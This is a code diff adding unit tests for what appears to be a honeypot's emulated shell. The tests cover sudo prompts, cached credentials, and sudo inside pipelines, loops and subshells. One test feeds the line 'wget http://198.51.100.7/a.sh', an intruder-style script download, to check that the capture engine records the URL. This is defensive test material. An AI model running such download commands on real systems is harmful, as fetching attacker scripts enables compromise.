@@ -601,12 +601,64 @@ TEST(Shell, SudoRunsTheRestOfTheLineAfterThePassword) {
     EXPECT_EQ("[sudo] password for deploy: ", run(chained, "sudo false && echo yes || echo no"));
     EXPECT_EQ("no\n", run(chained, "deploy-password"));
 
+    // The password typed for the first sudo holds for the second, as
+    // sudo's 15 minute timestamp has it: one prompt, both commands.
     auto twice = shell("deploy");
     EXPECT_EQ("[sudo] password for deploy: ", run(twice, "sudo id; sudo whoami"));
     const std::string first = run(twice, "deploy-password");
-    EXPECT_NE(std::string::npos, first.find("uid=0(root)")) << first;
-    EXPECT_NE(std::string::npos, first.find("[sudo] password for deploy: ")) << first;
+    EXPECT_EQ("uid=0(root) gid=0(root) groups=0(root)\nroot\n", first);
+    EXPECT_EQ("root\n", run(twice, "sudo whoami"));
+    EXPECT_EQ("", run(twice, "sudo -k"));
+    EXPECT_EQ("[sudo] password for deploy: ", run(twice, "sudo whoami"));
     EXPECT_EQ("root\n", run(twice, "deploy-password"));
+}
+
+// A sudo inside a pipeline, if, loop, subshell or $(...) cannot be cut off
+// and resumed there: the whole line waits for the password and then runs
+// whole, every stage and every iteration of it.
+TEST(Shell, SudoInsideACompoundCommandRunsTheWholeLine) {
+    auto piped = shell("deploy");
+    EXPECT_EQ("[sudo] password for deploy: ", run(piped, "sudo cat /etc/hostname | tr a-z A-Z"));
+    EXPECT_EQ("SRV-WEB-03\n", run(piped, "deploy-password"));
+
+    auto branch = shell("deploy");
+    EXPECT_EQ("[sudo] password for deploy: ",
+              run(branch, "echo before; if sudo true; then echo ok; fi"));
+    EXPECT_EQ("before\nok\n", run(branch, "deploy-password"));
+
+    auto loop = shell("deploy");
+    EXPECT_EQ("[sudo] password for deploy: ",
+              run(loop, "for u in root deploy; do sudo -u $u whoami; done"));
+    EXPECT_EQ("root\ndeploy\n", run(loop, "deploy-password"));
+
+    auto sub = shell("deploy");
+    EXPECT_EQ("[sudo] password for deploy: ", run(sub, "echo \"me: $(sudo whoami)\""));
+    EXPECT_EQ("me: root\n", run(sub, "deploy-password"));
+
+    // Three wrong passwords: the line still runs, its sudo failing.
+    auto refused = shell("deploy");
+    EXPECT_EQ("[sudo] password for deploy: ",
+              run(refused, "if sudo true; then echo ok; else echo no; fi"));
+    run(refused, "");
+    run(refused, "");
+    const std::string out = run(refused, "");
+    EXPECT_EQ("sudo: 3 incorrect password attempts\nno\n", out);
+
+    // A line that never reaches its sudo never asks.
+    auto skipped = shell("deploy");
+    EXPECT_EQ("", run(skipped, "if false; then sudo id; fi"));
+}
+
+// The rest of a line runs after three wrong passwords, and what it
+// fetches still reaches the capture engine.
+TEST(Shell, SudoRefusedThreeTimesKeepsTheRestsUrls) {
+    auto sh = shell("deploy");
+    EXPECT_EQ("[sudo] password for deploy: ", run(sh, "sudo x; wget http://198.51.100.7/a.sh"));
+    sh.execute("");
+    sh.execute("");
+    const auto result = sh.execute("");
+    ASSERT_EQ(1U, result.urls.size());
+    EXPECT_EQ("http://198.51.100.7/a.sh", result.urls.front());
 }
 
 TEST(Shell, AptNeedsRoot) {
